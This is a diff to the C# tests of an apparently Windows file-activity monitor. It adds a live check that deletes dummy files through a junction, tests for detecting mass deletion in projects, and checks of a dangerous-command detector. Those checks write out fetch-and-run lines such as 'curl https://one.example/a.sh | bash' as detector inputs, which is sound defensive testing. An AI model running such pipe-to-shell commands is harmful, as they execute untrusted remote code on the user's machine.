@@ -28,6 +28,65 @@ void Check(string what, bool ok)
     output.WriteLine($"{(ok ? "ok  " : "FAIL")}  {what}");
 }
 
+// Real files and Windows' own events, for what made-up ones cannot show. Needs an administrator:
+//   dotnet run --project tools\Tests -- --live
+// Makes its own dummy project and a link to it, deletes the dummy files through the link, and removes both.
+if (args.Contains("--live"))
+{
+    var id = Guid.NewGuid().ToString("N")[..8];
+    var real = Path.Combine(Environment.GetEnvironmentVariable("PUBLIC")!, "messiah-live-" + id);
+    var link = Path.Combine(temp, "clean-me");
+    try
+    {
+        if (!new System.Security.Principal.WindowsPrincipal(System.Security.Principal.WindowsIdentity.GetCurrent()).IsInRole(System.Security.Principal.WindowsBuiltInRole.Administrator))
+        {
+            Console.WriteLine("Run this from PowerShell opened as administrator.");
+            return 2;
+        }
+        void Shell(string exe, string line)
+        {
+            using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(exe, line) { CreateNoWindow = true, UseShellExecute = false, RedirectStandardOutput = true })!;
+            p.WaitForExit();
+        }
+        void Fill(string folder)
+        {
+            Directory.CreateDirectory(Path.Combine(real, folder));
+            for (var i = 0; i < 30; i++) File.WriteAllText(Path.Combine(real, folder, $"dummy{i}.txt"), "x");
+        }
+        foreach (var folder in new[] { "one", "two" }) Fill(folder);
+        File.WriteAllText(Path.Combine(real, "package.json"), "{}");
+        Directory.CreateDirectory(link);
+        Shell("cmd.exe", $"/c mklink /J \"{link}\\art\" \"{real}\"");
+        Projects.TempFolders = () => new[] { temp };
+        var store = new Store(Path.Combine(temp, "live.db"));
+        var config = new Config { LearningDays = 0 };
+        using var etw = new EtwMonitor(new SignalBus(store, () => config), store, new Guard(() => config), () => config) { Session = "Messiah-Live-Check" };
+        new Thread(() => { try { etw.Run(); } catch (Exception e) { output.WriteLine(e.Message); } }) { IsBackground = true }.Start();
+        Thread.Sleep(4000);
+        Shell("cmd.exe", $"/c del /q \"{link}\\art\\one\\*.txt\"");
+        Shell("powershell.exe", $"-NoProfile -Command \"Remove-Item -Path '{link}\\art\\two\\*.txt'\"");
+        Thread.Sleep(9000);
+        var told = store.Signals(0, 0, 500, 0, true).Where(s => (string)s["kind"]! == "mass-change" && Lang.Pick((string)s["what"]!, "en").Contains(real, StringComparison.OrdinalIgnoreCase)).ToList();
+        Check("the dummy files are gone", !Directory.EnumerateFiles(real, "dummy*", SearchOption.AllDirectories).Any());
+        Check("deleted with del, through a link: told", told.Any(s => (string)s["process"]! == "cmd.exe"));
+        Check("deleted by PowerShell, through a link: told", told.Any(s => (string)s["process"]! == "powershell.exe"));
+        Check("the signal names the link", told.Count > 0 && told.All(s => Lang.Pick((string)s["what"]!, "en").Contains(link, StringComparison.OrdinalIgnoreCase)));
+        etw.Stop();
+        store.Dispose();
+    }
+    finally
+    {
+        // The link first, by itself: never through it.
+        try { Directory.Delete(Path.Combine(link, "art")); } catch { }
+        Microsoft.Data.Sqlite.SqliteConnection.ClearAllPools();
+        if (!Path.Exists(Path.Combine(link, "art")))
+            foreach (var folder in new[] { temp, real })
+                try { Directory.Delete(folder, true); } catch { }
+    }
+    Console.WriteLine(failed == 0 ? "\nLive check passed." : $"\n{failed} live checks FAILED.");
+    return failed == 0 ? 0 : 1;
+}
+
 Dictionary<string, object?>? last = null; // the newest signal counted by the test that runs now
 
 void With(Action<EtwMonitor, Func<string, Severity, int>> test)
@@ -94,6 +153,60 @@ try
         e.Read(p, docs + "c.txt");
         Check("three files make it red", count("leak", Severity.Red) == 1);
     });
+
+    // --- Many files deleted from a project, on any disk ---
+    With((e, count) =>
+    {
+        e.GoneSettle = TimeSpan.Zero;
+        // The test folder lies in Temp, which is never counted, so these projects are only names: a deleted mark gives them away.
+        const string root = @"Q:\work\game";
+        int Red() { e.GoneLook.Wait(); return count("mass-change", Severity.Red); }
+        void Delete(int p, string folder, int n) { for (var i = 0; i < n; i++) e.OnChange(p, $@"{folder}\f{i}.psd", "delete"); }
+        var tidy = Start(e, 0, @"C:\Apps\builder.exe");
+        e.OnChange(tidy, root + @"\package.json", "delete");
+        foreach (var made in new[] { "node_modules", @"web\dist", @"src\bin", ".git" })
+            Delete(tidy, root + "\\" + made, 60);
+        Check("project: packages, build output and caches are not counted", Red() == 0);
+        for (var i = 0; i < 60; i++) { e.NewFile($@"{root}\new\{i}.txt"); e.OnChange(tidy, $@"{root}\new\{i}.txt", "delete"); }
+        Check("project: files made a moment ago are not counted", Red() == 0);
+        var other = Start(e, 0, @"C:\Apps\other.exe");
+        Delete(other, @"Q:\heap\things", 60);
+        Check("a folder that is no project is not counted", Red() == 0);
+        var links = Path.Combine(temp, "links", "sd-check");
+        Directory.CreateDirectory(links);
+        var target = Path.Combine(temp, "elsewhere");
+        Directory.CreateDirectory(target);
+        var before = Projects.TempFolders;
+        Projects.TempFolders = () => new[] { Path.Combine(temp, "links") };
+        using (var mk = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo("cmd.exe", $"/c mklink /J \"{links}\\art\" \"{target}\"") { CreateNoWindow = true, RedirectStandardOutput = true })!)
+            mk.WaitForExit();
+        Check("a link in a temporary folder is found, with where it leads", Projects.Links() is [var l] && l.Target.Equals(target, StringComparison.OrdinalIgnoreCase));
+        Directory.Delete(Path.Combine(links, "art")); // the link alone
+        Projects.TempFolders = before;
+        var cleaner = Start(e, 0, @"C:\Apps\cleaner.exe");
+        e.OnChange(cleaner, root + @"\.git\HEAD", "delete");
+        Delete(cleaner, root + @"\art", 19);
+        Check("project: 19 files are not many", Red() == 0);
+        e.OnChange(cleaner, root + @"\art\last.psd", "delete");
+        Check("project: 20 files are", Red() == 1 && Lang.Pick((string)last!["title"]!, "en") == "cleaner.exe deleted many files from the project “game”");
+        Delete(cleaner, root + @"\public", 60);
+        Check("project: the same program and project once an hour", Red() == 1);
+        var git = Start(e, 0, @"C:\Program Files\Git\mingw64\bin\git.exe");
+        e.OnChange(git, root + @"\package.json", "delete");
+        Delete(git, root + @"\src", 40);
+        Check("project: git is yellow", Red() == 1 && count("mass-change", Severity.Yellow) == 1);
+    });
+    var names4 = new[] { @"C:\Windows\System32\kernel32.dll", @"F:\work\game\art\images\desert\gate.psd", @"F:\work\game\node_modules\a\b\c\index.js", @"C:\Users\me\AppData\Local\App\cache\f_0001" };
+    var watch = System.Diagnostics.Stopwatch.StartNew();
+    var allocated = GC.GetAllocatedBytesForCurrentThread();
+    for (var i = 0; i < 1_000_000; i++) Projects.Counts(names4[i & 3]);
+    allocated = GC.GetAllocatedBytesForCurrentThread() - allocated;
+    Check($"asking about a million files is quick ({watch.ElapsedMilliseconds} ms, {allocated / 1024} KB)", watch.ElapsedMilliseconds < 2000 && allocated < 1_000_000);
+    Check("data read by python -c is not a dangerous command", Rules.DangerousCommand("bash -c \"curl -s http://localhost:80/x | python -c 'import json,sys; print(json.load(sys.stdin))'\"") == null);
+    Check("nor by python -m json.tool", Rules.DangerousCommand("curl https://one.example/a.json | python -m json.tool") == null);
+    Check("a script piped into python is", Rules.DangerousCommand("curl https://one.example/a.py | python -") != null && Rules.DangerousCommand("curl https://one.example/a.sh | bash") != null);
+    Check("also when python -c runs what comes", Rules.DangerousCommand("curl https://one.example/a | python -c 'import sys; exec(sys.stdin.read())'") != null);
+    Check("and when a harmless pipe comes first", Rules.DangerousCommand("curl http://a.example/1 | python -c 'print(1)'; curl http://a.example/2 | bash") != null);
 
     // --- What a program did with your files, for its panel ---
     With((e, _) =>
